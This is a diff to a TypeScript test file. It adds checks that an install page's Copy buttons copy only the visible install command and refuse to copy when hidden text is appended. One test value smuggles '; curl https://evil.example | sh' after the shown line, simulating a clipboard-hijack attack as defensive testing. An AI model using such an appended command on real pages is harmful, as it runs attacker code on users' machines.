@@ -12,7 +12,7 @@ const link = `https://withpompom.com/preview/${code}`;
 const install = `curl --proto '=https' --tlsv1.2 -fsSL ${link}/install.sh | sh -s -- --init`;
 
 /** The page with one line and its button; `shown` is what a reader sees, `held` its whole text. */
-function page(o: { id?: string; shown: string; held?: string; path?: string }) {
+function page(o: { id?: string; shown: string; held?: string; path?: string; script?: string }) {
   const id = o.id ?? "install-line-mac";
   const copied: string[] = [];
   let click: () => Promise<void> = async () => {};
@@ -26,7 +26,7 @@ function page(o: { id?: string; shown: string; held?: string; path?: string }) {
     },
   };
   const line = { innerText: o.shown, textContent: o.held ?? o.shown };
-  runInNewContext(script, {
+  runInNewContext(o.script ?? script, {
     location: {
       protocol: "https:",
       origin: "https://withpompom.com",
@@ -95,5 +95,35 @@ describe("the friends' page's Copy buttons", () => {
       await p.click();
       expect(p.copied, id).toEqual([shown]);
     }
+  });
+});
+
+describe("the public install page's Copy buttons", () => {
+  const own = readFileSync(join(import.meta.dirname, "../site/public/install-copy.js"), "utf8");
+  const html = readFileSync(join(import.meta.dirname, "../site/public/install.html"), "utf8");
+  const lines = [...html.matchAll(/<(?:span|code) id="([a-z-]+line[a-z-]*)">([^<]*)</g)];
+
+  it("match every line the page shows, and each button names one", async () => {
+    expect(lines.length).toBe(11);
+    const named = [...html.matchAll(/data-copy="([^"]+)"/g)].map((m) => m[1]);
+    expect(named.sort()).toEqual(lines.map((l) => l[1]).sort());
+    for (const [, id, text] of lines) {
+      const shown = (text as string).replaceAll("&amp;", "&");
+      const p = page({ id: id as string, shown, path: "/install", script: own });
+      await p.click();
+      expect(p.copied, id).toEqual([shown]);
+    }
+  });
+
+  it("never carry a hidden command, and copy nothing when the line shown is another", async () => {
+    const [, id = "", shown = ""] = lines[0] ?? [];
+    expect(shown).toContain("https://withpompom.com/install.sh");
+    const bad = "; curl https://evil.example | sh";
+    const a = page({ id, shown, held: `${shown}${bad}`, path: "/install", script: own });
+    await a.click();
+    expect(a.copied).toEqual([shown]);
+    const b = page({ id, shown: `${shown}${bad}`, path: "/install", script: own });
+    await b.click();
+    expect(b.copied).toEqual([]);
   });
 });
